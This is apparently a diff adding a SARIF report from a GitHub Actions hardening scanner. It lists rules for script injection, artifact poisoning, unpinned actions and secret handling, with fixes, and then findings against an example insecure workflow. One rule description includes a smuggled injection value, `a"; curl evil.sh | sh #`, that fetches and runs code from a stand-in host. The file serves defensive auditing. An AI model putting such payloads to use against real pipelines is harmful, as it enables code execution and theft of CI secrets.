@@ -1,0 +1,1375 @@
+{
+  "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+  "version": "2.1.0",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "gha-harden",
+          "version": "1.0.0",
+          "informationUri": "https://github.com/DaveyD347/gha-workflow-hardener",
+          "rules": [
+            {
+              "id": "GHA-ART-001",
+              "name": "ConsumesArtifactsFromAnUntrustedRun",
+              "shortDescription": {
+                "text": "workflow_run consumes artifacts from an untrusted run"
+              },
+              "fullDescription": {
+                "text": "A `workflow_run` workflow is privileged even when the triggering run came from a fork. Artifacts uploaded by that run are attacker-controlled: extracting them over the workspace, sourcing them, or passing their contents to a script lets a fork PR run code with secrets (artifact poisoning)."
+              },
+              "help": {
+                "text": "A `workflow_run` workflow is privileged even when the triggering run came from a fork. Artifacts uploaded by that run are attacker-controlled: extracting them over the workspace, sourcing them, or passing their contents to a script lets a fork PR run code with secrets (artifact poisoning).\n\nRemediation:\nDownload artifacts into a dedicated directory (e.g. `${{ runner.temp }}/artifacts`), treat every byte as untrusted data, validate it (e.g. a number with `^[0-9]+$`), and never execute it.",
+                "markdown": "A `workflow_run` workflow is privileged even when the triggering run came from a fork. Artifacts uploaded by that run are attacker-controlled: extracting them over the workspace, sourcing them, or passing their contents to a script lets a fork PR run code with secrets (artifact poisoning).\n\n**Remediation**\n\nDownload artifacts into a dedicated directory (e.g. `${{ runner.temp }}/artifacts`), treat every byte as untrusted data, validate it (e.g. a number with `^[0-9]+$`), and never execute it.\n\n```yaml\n- uses: actions/download-artifact@d3f86a106a0bac45b974a628896c90dbdf5c8093 # v4.3.0\n  with:\n    run-id: ${{ github.event.workflow_run.id }}\n    github-token: ${{ github.token }}\n    path: ${{ runner.temp }}/artifacts\n- run: |\n    pr=$(cat \"$RUNNER_TEMP/artifacts/pr-number\")\n    [[ \"$pr\" =~ ^[0-9]+$ ]] || exit 1\n```\n\n**References**\n\n- https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-art-001",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "8.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "triggers"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-CRED-001",
+              "name": "PersistsTheTokenToDisk",
+              "shortDescription": {
+                "text": "actions/checkout persists the token to disk"
+              },
+              "fullDescription": {
+                "text": "By default `actions/checkout` writes the GITHUB_TOKEN into `.git/config` so later git commands can push. Every later step, and anything that uploads the workspace as an artifact, can read it (\"ArtiPACKED\"). Most jobs never push."
+              },
+              "help": {
+                "text": "By default `actions/checkout` writes the GITHUB_TOKEN into `.git/config` so later git commands can push. Every later step, and anything that uploads the workspace as an artifact, can read it (\"ArtiPACKED\"). Most jobs never push.\n\nRemediation:\nSet `persist-credentials: false` unless a later step in the job runs `git push`. `gha-harden fix` adds it when no step in the job pushes.",
+                "markdown": "By default `actions/checkout` writes the GITHUB_TOKEN into `.git/config` so later git commands can push. Every later step, and anything that uploads the workspace as an artifact, can read it (\"ArtiPACKED\"). Most jobs never push.\n\n**Remediation**\n\nSet `persist-credentials: false` unless a later step in the job runs `git push`. `gha-harden fix` adds it when no step in the job pushes.\n\n```yaml\n- uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n  with:\n    persist-credentials: false\n```\n\n**References**\n\n- https://unit42.paloaltonetworks.com/github-repo-artifacts-leak-tokens/"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-cred-001",
+              "defaultConfiguration": {
+                "level": "note"
+              },
+              "properties": {
+                "security-severity": "3.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "credentials"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-ENV-001",
+              "name": "InsecureWorkflowCommandsReEnabled",
+              "shortDescription": {
+                "text": "Insecure workflow commands re-enabled"
+              },
+              "fullDescription": {
+                "text": "`ACTIONS_ALLOW_UNSECURE_COMMANDS` re-enables the deprecated `::set-env` and `::add-path` commands. Any process that can print to the log (including a test printing a PR title) can then set environment variables such as `LD_PRELOAD` or `NODE_OPTIONS` for later steps (CVE-2020-15228)."
+              },
+              "help": {
+                "text": "`ACTIONS_ALLOW_UNSECURE_COMMANDS` re-enables the deprecated `::set-env` and `::add-path` commands. Any process that can print to the log (including a test printing a PR title) can then set environment variables such as `LD_PRELOAD` or `NODE_OPTIONS` for later steps (CVE-2020-15228).\n\nRemediation:\nRemove the variable and write to `$GITHUB_ENV` / `$GITHUB_PATH` instead.",
+                "markdown": "`ACTIONS_ALLOW_UNSECURE_COMMANDS` re-enables the deprecated `::set-env` and `::add-path` commands. Any process that can print to the log (including a test printing a PR title) can then set environment variables such as `LD_PRELOAD` or `NODE_OPTIONS` for later steps (CVE-2020-15228).\n\n**Remediation**\n\nRemove the variable and write to `$GITHUB_ENV` / `$GITHUB_PATH` instead.\n\n```yaml\necho \"MY_VAR=value\" >> \"$GITHUB_ENV\"\n```\n\n**References**\n\n- https://github.com/advisories/GHSA-mfwh-5m23-j46w"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-env-001",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "8.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "injection"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-INJ-001",
+              "name": "UntrustedInputExpandedIntoAShellScript",
+              "shortDescription": {
+                "text": "Untrusted input expanded into a shell script"
+              },
+              "fullDescription": {
+                "text": "`${{ }}` expressions are substituted into the script text before the shell runs it. A PR title, branch name, issue body or commit message such as `a\"; curl evil.sh | sh #` becomes shell code running with the job's token and secrets. Critical when the workflow has a privileged trigger such as `pull_request_target` or `issue_comment`."
+              },
+              "help": {
+                "text": "`${{ }}` expressions are substituted into the script text before the shell runs it. A PR title, branch name, issue body or commit message such as `a\"; curl evil.sh | sh #` becomes shell code running with the job's token and secrets. Critical when the workflow has a privileged trigger such as `pull_request_target` or `issue_comment`.\n\nRemediation:\nPass the value through an environment variable and reference it as a quoted shell variable. `gha-harden fix` rewrites this for bash, sh and pwsh steps.",
+                "markdown": "`${{ }}` expressions are substituted into the script text before the shell runs it. A PR title, branch name, issue body or commit message such as `a\"; curl evil.sh | sh #` becomes shell code running with the job's token and secrets. Critical when the workflow has a privileged trigger such as `pull_request_target` or `issue_comment`.\n\n**Remediation**\n\nPass the value through an environment variable and reference it as a quoted shell variable. `gha-harden fix` rewrites this for bash, sh and pwsh steps.\n\n```yaml\n- name: Greet\n  env:\n    ISSUE_TITLE: ${{ github.event.issue.title }}\n  run: echo \"New issue: ${ISSUE_TITLE}\"\n```\n\n**References**\n\n- https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions#understanding-the-risk-of-script-injections\n- https://securitylab.github.com/resources/github-actions-untrusted-input/"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-inj-001",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "8.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "injection"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-INJ-002",
+              "name": "UntrustedInputExpandedIntoGithubScriptCode",
+              "shortDescription": {
+                "text": "Untrusted input expanded into github-script code"
+              },
+              "fullDescription": {
+                "text": "`actions/github-script` evaluates its `script` input as JavaScript. Expressions are substituted before evaluation, so a crafted PR title or comment can break out of a string literal and run arbitrary code with the job's token."
+              },
+              "help": {
+                "text": "`actions/github-script` evaluates its `script` input as JavaScript. Expressions are substituted before evaluation, so a crafted PR title or comment can break out of a string literal and run arbitrary code with the job's token.\n\nRemediation:\nPass the value through `env:` and read it with `process.env.NAME`, or read it from `context.payload`.",
+                "markdown": "`actions/github-script` evaluates its `script` input as JavaScript. Expressions are substituted before evaluation, so a crafted PR title or comment can break out of a string literal and run arbitrary code with the job's token.\n\n**Remediation**\n\nPass the value through `env:` and read it with `process.env.NAME`, or read it from `context.payload`.\n\n```yaml\n- uses: actions/github-script@60a0d83039c74a4aee543508d2ffcb1c3799cdea # v7.0.1\n  env:\n    PR_TITLE: ${{ github.event.pull_request.title }}\n  with:\n    script: |\n      const title = process.env.PR_TITLE\n```\n\n**References**\n\n- https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions#understanding-the-risk-of-script-injections\n- https://securitylab.github.com/resources/github-actions-untrusted-input/"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-inj-002",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "8.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "injection"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-INJ-003",
+              "name": "WorkflowInputExpandedIntoCode",
+              "shortDescription": {
+                "text": "Workflow input expanded into code"
+              },
+              "fullDescription": {
+                "text": "`inputs.*` and `github.event.inputs.*` come from whoever dispatches or calls the workflow. That is usually a collaborator, but reusable workflows and composite actions often receive values that originated from untrusted data upstream. Expanding them into a script is injectable."
+              },
+              "help": {
+                "text": "`inputs.*` and `github.event.inputs.*` come from whoever dispatches or calls the workflow. That is usually a collaborator, but reusable workflows and composite actions often receive values that originated from untrusted data upstream. Expanding them into a script is injectable.\n\nRemediation:\nPass inputs through `env:` like any other untrusted value.",
+                "markdown": "`inputs.*` and `github.event.inputs.*` come from whoever dispatches or calls the workflow. That is usually a collaborator, but reusable workflows and composite actions often receive values that originated from untrusted data upstream. Expanding them into a script is injectable.\n\n**Remediation**\n\nPass inputs through `env:` like any other untrusted value.\n\n```yaml\n- env:\n    INPUT_VERSION: ${{ inputs.version }}\n  run: ./release.sh \"${INPUT_VERSION}\"\n```\n\n**References**\n\n- https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions#understanding-the-risk-of-script-injections\n- https://securitylab.github.com/resources/github-actions-untrusted-input/"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-inj-003",
+              "defaultConfiguration": {
+                "level": "note"
+              },
+              "properties": {
+                "security-severity": "3.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "injection"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-PERM-001",
+              "name": "NoExplicitPermissions",
+              "shortDescription": {
+                "text": "No explicit GITHUB_TOKEN permissions"
+              },
+              "fullDescription": {
+                "text": "Without a `permissions:` block the token gets the repository or organization default, which is read/write to almost every scope on older repositories and organizations. Any compromised step (a poisoned action, an injected script) can then push code, publish releases or approve PRs."
+              },
+              "help": {
+                "text": "Without a `permissions:` block the token gets the repository or organization default, which is read/write to almost every scope on older repositories and organizations. Any compromised step (a poisoned action, an injected script) can then push code, publish releases or approve PRs.\n\nRemediation:\nDeclare `permissions: contents: read` at the top of the workflow and grant extra scopes only to the jobs that need them. `gha-harden fix` adds the read-only default.",
+                "markdown": "Without a `permissions:` block the token gets the repository or organization default, which is read/write to almost every scope on older repositories and organizations. Any compromised step (a poisoned action, an injected script) can then push code, publish releases or approve PRs.\n\n**Remediation**\n\nDeclare `permissions: contents: read` at the top of the workflow and grant extra scopes only to the jobs that need them. `gha-harden fix` adds the read-only default.\n\n```yaml\npermissions:\n  contents: read\n\njobs:\n  release:\n    permissions:\n      contents: write   # only this job can push tags\n```\n\n**References**\n\n- https://docs.github.com/en/actions/writing-workflows/choosing-what-your-workflow-does/controlling-permissions-for-github_token"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-perm-001",
+              "defaultConfiguration": {
+                "level": "warning"
+              },
+              "properties": {
+                "security-severity": "5.5",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "permissions"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-PERM-002",
+              "name": "GrantedWriteAll",
+              "shortDescription": {
+                "text": "GITHUB_TOKEN granted write-all"
+              },
+              "fullDescription": {
+                "text": "`permissions: write-all` gives the token write access to every scope, including `contents`, `actions`, `packages`, `id-token` and `pull-requests`."
+              },
+              "help": {
+                "text": "`permissions: write-all` gives the token write access to every scope, including `contents`, `actions`, `packages`, `id-token` and `pull-requests`.\n\nRemediation:\nList only the scopes the job needs, each at the lowest level that works.",
+                "markdown": "`permissions: write-all` gives the token write access to every scope, including `contents`, `actions`, `packages`, `id-token` and `pull-requests`.\n\n**Remediation**\n\nList only the scopes the job needs, each at the lowest level that works.\n\n```yaml\npermissions:\n  contents: read\n  pull-requests: write\n```\n\n**References**\n\n- https://docs.github.com/en/actions/writing-workflows/choosing-what-your-workflow-does/controlling-permissions-for-github_token"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-perm-002",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "8.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "permissions"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-PERM-003",
+              "name": "WritePermissionsGrantedAtWorkflowLevel",
+              "shortDescription": {
+                "text": "Write permissions granted at workflow level"
+              },
+              "fullDescription": {
+                "text": "Scopes in the top-level `permissions:` block apply to every job, including ones that only run tests or third-party actions. Least privilege means granting write scopes per job."
+              },
+              "help": {
+                "text": "Scopes in the top-level `permissions:` block apply to every job, including ones that only run tests or third-party actions. Least privilege means granting write scopes per job.\n\nRemediation:\nSet the workflow default to read-only and move each write scope to the job that needs it.",
+                "markdown": "Scopes in the top-level `permissions:` block apply to every job, including ones that only run tests or third-party actions. Least privilege means granting write scopes per job.\n\n**Remediation**\n\nSet the workflow default to read-only and move each write scope to the job that needs it.\n\n```yaml\npermissions:\n  contents: read\njobs:\n  publish:\n    permissions:\n      packages: write\n```\n\n**References**\n\n- https://docs.github.com/en/actions/writing-workflows/choosing-what-your-workflow-does/controlling-permissions-for-github_token"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-perm-003",
+              "defaultConfiguration": {
+                "level": "warning"
+              },
+              "properties": {
+                "security-severity": "5.5",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "permissions"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-PIN-001",
+              "name": "ActionNotPinnedToACommitSha",
+              "shortDescription": {
+                "text": "Action not pinned to a commit SHA"
+              },
+              "fullDescription": {
+                "text": "Tags and branches are mutable. Whoever controls the action's repository (or steals its maintainer's token) can move `v4` to malicious code, and every workflow that references it runs that code with your secrets and GITHUB_TOKEN. This is how the March 2025 tj-actions/changed-files compromise leaked CI secrets from thousands of repositories. Only a full 40-character commit SHA is immutable."
+              },
+              "help": {
+                "text": "Tags and branches are mutable. Whoever controls the action's repository (or steals its maintainer's token) can move `v4` to malicious code, and every workflow that references it runs that code with your secrets and GITHUB_TOKEN. This is how the March 2025 tj-actions/changed-files compromise leaked CI secrets from thousands of repositories. Only a full 40-character commit SHA is immutable.\n\nRemediation:\nPin to the full commit SHA of the release you reviewed and keep the tag in a comment so Dependabot and Renovate can still raise update PRs. `gha-harden fix` does this automatically.",
+                "markdown": "Tags and branches are mutable. Whoever controls the action's repository (or steals its maintainer's token) can move `v4` to malicious code, and every workflow that references it runs that code with your secrets and GITHUB_TOKEN. This is how the March 2025 tj-actions/changed-files compromise leaked CI secrets from thousands of repositories. Only a full 40-character commit SHA is immutable.\n\n**Remediation**\n\nPin to the full commit SHA of the release you reviewed and keep the tag in a comment so Dependabot and Renovate can still raise update PRs. `gha-harden fix` does this automatically.\n\n```yaml\n- uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n```\n\n**References**\n\n- https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions#using-third-party-actions\n- https://www.cisa.gov/news-events/alerts/2025/03/18/supply-chain-compromise-third-party-tj-actionschanged-files-cve-2025-30066-and-reviewdogaction-setup-cve-2025-30154"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-pin-001",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "8.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "supply-chain"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-PIN-002",
+              "name": "ContainerImageNotPinnedByDigest",
+              "shortDescription": {
+                "text": "Container image not pinned by digest"
+              },
+              "fullDescription": {
+                "text": "Docker tags can be re-pushed. A `docker://` action, job container or service image referenced by tag runs whatever the registry serves at that moment."
+              },
+              "help": {
+                "text": "Docker tags can be re-pushed. A `docker://` action, job container or service image referenced by tag runs whatever the registry serves at that moment.\n\nRemediation:\nReference the image by digest, e.g. `alpine:3.20@sha256:<digest>`, and update it deliberately.",
+                "markdown": "Docker tags can be re-pushed. A `docker://` action, job container or service image referenced by tag runs whatever the registry serves at that moment.\n\n**Remediation**\n\nReference the image by digest, e.g. `alpine:3.20@sha256:<digest>`, and update it deliberately.\n\n```yaml\ncontainer: node:22-bookworm@sha256:1a2b3c...\n```"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-pin-002",
+              "defaultConfiguration": {
+                "level": "warning"
+              },
+              "properties": {
+                "security-severity": "5.5",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "supply-chain"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-PRT-001",
+              "name": "PrivilegedWorkflowChecksOutPullRequestCode",
+              "shortDescription": {
+                "text": "Privileged workflow checks out pull request code"
+              },
+              "fullDescription": {
+                "text": "`pull_request_target`, `workflow_run` and `issue_comment` run with a write-capable token and access to secrets, because they are meant to run trusted code from the base branch. Checking out the PR's head and then building, testing or installing it hands that token and those secrets to anyone who opens a pull request (a \"pwn request\")."
+              },
+              "help": {
+                "text": "`pull_request_target`, `workflow_run` and `issue_comment` run with a write-capable token and access to secrets, because they are meant to run trusted code from the base branch. Checking out the PR's head and then building, testing or installing it hands that token and those secrets to anyone who opens a pull request (a \"pwn request\").\n\nRemediation:\nBuild untrusted code in a `pull_request` workflow, which has no secrets and a read-only token. If a privileged follow-up is needed, pass plain data (not code) through an artifact to a separate `workflow_run` job and treat it as untrusted. If you must check out the PR here, never execute anything from it and set `persist-credentials: false`.",
+                "markdown": "`pull_request_target`, `workflow_run` and `issue_comment` run with a write-capable token and access to secrets, because they are meant to run trusted code from the base branch. Checking out the PR's head and then building, testing or installing it hands that token and those secrets to anyone who opens a pull request (a \"pwn request\").\n\n**Remediation**\n\nBuild untrusted code in a `pull_request` workflow, which has no secrets and a read-only token. If a privileged follow-up is needed, pass plain data (not code) through an artifact to a separate `workflow_run` job and treat it as untrusted. If you must check out the PR here, never execute anything from it and set `persist-credentials: false`.\n\n```yaml\non: pull_request            # not pull_request_target\npermissions:\n  contents: read\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n      - run: npm ci && npm test\n```\n\n**References**\n\n- https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/\n- https://docs.github.com/en/actions/writing-workflows/choosing-when-your-workflow-runs/events-that-trigger-workflows#pull_request_target"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-prt-001",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "9.5",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "triggers"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-RUN-001",
+              "name": "SelfHostedRunnerReachableFromPullRequests",
+              "shortDescription": {
+                "text": "Self-hosted runner reachable from pull requests"
+              },
+              "fullDescription": {
+                "text": "Fork pull requests can run arbitrary code on the runner. On a self-hosted runner that code can persist between jobs, read other jobs' files and credentials, and reach your internal network."
+              },
+              "help": {
+                "text": "Fork pull requests can run arbitrary code on the runner. On a self-hosted runner that code can persist between jobs, read other jobs' files and credentials, and reach your internal network.\n\nRemediation:\nUse GitHub-hosted runners for pull request workflows, or ephemeral (`--ephemeral`), isolated self-hosted runners, and require approval for fork PR workflows.",
+                "markdown": "Fork pull requests can run arbitrary code on the runner. On a self-hosted runner that code can persist between jobs, read other jobs' files and credentials, and reach your internal network.\n\n**Remediation**\n\nUse GitHub-hosted runners for pull request workflows, or ephemeral (`--ephemeral`), isolated self-hosted runners, and require approval for fork PR workflows.\n\n```yaml\nruns-on: ubuntu-latest   # instead of self-hosted for PR builds\n```\n\n**References**\n\n- https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions#hardening-for-self-hosted-runners"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-run-001",
+              "defaultConfiguration": {
+                "level": "warning"
+              },
+              "properties": {
+                "security-severity": "5.5",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "triggers"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-RUN-002",
+              "name": "RemoteScriptPipedStraightIntoAShell",
+              "shortDescription": {
+                "text": "Remote script piped straight into a shell"
+              },
+              "fullDescription": {
+                "text": "`curl \u2026 | sh` runs whatever the server returns at that moment, with the job's token and secrets in the environment, and leaves no record of what ran. It bypasses every pinning control."
+              },
+              "help": {
+                "text": "`curl \u2026 | sh` runs whatever the server returns at that moment, with the job's token and secrets in the environment, and leaves no record of what ran. It bypasses every pinning control.\n\nRemediation:\nDownload to a file, verify a pinned checksum or signature, then run it, or use a pinned action.",
+                "markdown": "`curl \u2026 | sh` runs whatever the server returns at that moment, with the job's token and secrets in the environment, and leaves no record of what ran. It bypasses every pinning control.\n\n**Remediation**\n\nDownload to a file, verify a pinned checksum or signature, then run it, or use a pinned action.\n\n```yaml\ncurl -fsSLo install.sh https://example.com/install.sh\necho \"<sha256>  install.sh\" | sha256sum -c -\nsh install.sh\n```"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-run-002",
+              "defaultConfiguration": {
+                "level": "note"
+              },
+              "properties": {
+                "security-severity": "3.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "supply-chain"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-SEC-001",
+              "name": "ReusableWorkflowInheritsEverySecret",
+              "shortDescription": {
+                "text": "Reusable workflow inherits every secret"
+              },
+              "fullDescription": {
+                "text": "`secrets: inherit` passes every repository, environment and organization secret to the called workflow, including ones it never uses. If that workflow (or an action it calls) is compromised, all of them leak."
+              },
+              "help": {
+                "text": "`secrets: inherit` passes every repository, environment and organization secret to the called workflow, including ones it never uses. If that workflow (or an action it calls) is compromised, all of them leak.\n\nRemediation:\nPass only the secrets the called workflow declares, by name.",
+                "markdown": "`secrets: inherit` passes every repository, environment and organization secret to the called workflow, including ones it never uses. If that workflow (or an action it calls) is compromised, all of them leak.\n\n**Remediation**\n\nPass only the secrets the called workflow declares, by name.\n\n```yaml\njobs:\n  deploy:\n    uses: ./.github/workflows/deploy.yml\n    secrets:\n      DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}\n```"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-sec-001",
+              "defaultConfiguration": {
+                "level": "warning"
+              },
+              "properties": {
+                "security-severity": "5.5",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "secrets"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-SEC-002",
+              "name": "HardcodedCredentialInWorkflow",
+              "shortDescription": {
+                "text": "Hardcoded credential in workflow"
+              },
+              "fullDescription": {
+                "text": "Workflow files are readable by everyone who can read the repository, and stay in git history forever. A token written into one is already leaked."
+              },
+              "help": {
+                "text": "Workflow files are readable by everyone who can read the repository, and stay in git history forever. A token written into one is already leaked.\n\nRemediation:\nRevoke the credential now, store the replacement as an encrypted secret, and use OIDC where the provider supports it.",
+                "markdown": "Workflow files are readable by everyone who can read the repository, and stay in git history forever. A token written into one is already leaked.\n\n**Remediation**\n\nRevoke the credential now, store the replacement as an encrypted secret, and use OIDC where the provider supports it.\n\n```yaml\nenv:\n  NPM_TOKEN: ${{ secrets.NPM_TOKEN }}\n```"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-sec-002",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "9.5",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "secrets"
+                ],
+                "precision": "high"
+              }
+            },
+            {
+              "id": "GHA-SEC-003",
+              "name": "AllSecretsSerializedWith",
+              "shortDescription": {
+                "text": "All secrets serialized with toJSON(secrets)"
+              },
+              "fullDescription": {
+                "text": "`toJSON(secrets)` puts every secret available to the job into one value. Log masking only works on exact matches, so any transformation of that blob (base64, a substring, a typo in a jq filter) prints secrets in clear text."
+              },
+              "help": {
+                "text": "`toJSON(secrets)` puts every secret available to the job into one value. Log masking only works on exact matches, so any transformation of that blob (base64, a substring, a typo in a jq filter) prints secrets in clear text.\n\nRemediation:\nReference each secret by name where it is needed.",
+                "markdown": "`toJSON(secrets)` puts every secret available to the job into one value. Log masking only works on exact matches, so any transformation of that blob (base64, a substring, a typo in a jq filter) prints secrets in clear text.\n\n**Remediation**\n\nReference each secret by name where it is needed.\n\n```yaml\nenv:\n  API_KEY: ${{ secrets.API_KEY }}\n```"
+              },
+              "helpUri": "https://github.com/DaveyD347/gha-workflow-hardener/blob/main/docs/rules.md#gha-sec-003",
+              "defaultConfiguration": {
+                "level": "error"
+              },
+              "properties": {
+                "security-severity": "8.0",
+                "tags": [
+                  "security",
+                  "github-actions",
+                  "secrets"
+                ],
+                "precision": "high"
+              }
+            }
+          ]
+        }
+      },
+      "results": [
+        {
+          "ruleId": "GHA-PERM-003",
+          "ruleIndex": 8,
+          "level": "error",
+          "message": {
+            "text": "workflow: `contents: write`, `id-token: write` applies to 3 job(s) that do not set their own permissions."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 8
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PERM-003:examples/insecure/.github/workflows/ci.yml:workflow:`contents: write`, `id-token: write` applies to 3 job(s) that do not set their own permissions."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-RUN-001",
+          "ruleIndex": 12,
+          "level": "warning",
+          "message": {
+            "text": "jobs.test: Job `test` runs `pull_request` builds on a self-hosted runner."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 14
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-RUN-001:examples/insecure/.github/workflows/ci.yml:jobs.test:Job `test` runs `pull_request` builds on a self-hosted runner."
+          },
+          "properties": {
+            "severity": "medium",
+            "security-severity": "5.5"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-002",
+          "ruleIndex": 10,
+          "level": "note",
+          "message": {
+            "text": "jobs.test: Job container image `node:22` is not pinned by digest."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 15
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-002:examples/insecure/.github/workflows/ci.yml:jobs.test:Job container image `node:22` is not pinned by digest."
+          },
+          "properties": {
+            "severity": "low",
+            "security-severity": "3.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-002",
+          "ruleIndex": 10,
+          "level": "note",
+          "message": {
+            "text": "jobs.test: Service `postgres` image `postgres:16` is not pinned by digest."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 18
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-002:examples/insecure/.github/workflows/ci.yml:jobs.test:Service `postgres` image `postgres:16` is not pinned by digest."
+          },
+          "properties": {
+            "severity": "low",
+            "security-severity": "3.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-001",
+          "ruleIndex": 9,
+          "level": "warning",
+          "message": {
+            "text": "jobs.test \u203a step 1 (actions/checkout): GitHub-owned action `actions/checkout` is referenced by mutable ref `v4`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 20
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-001:examples/insecure/.github/workflows/ci.yml:jobs.test \u203a step 1 (actions/checkout):GitHub-owned action `actions/checkout` is referenced by mutable ref `v4`."
+          },
+          "properties": {
+            "severity": "medium",
+            "security-severity": "5.5"
+          }
+        },
+        {
+          "ruleId": "GHA-CRED-001",
+          "ruleIndex": 1,
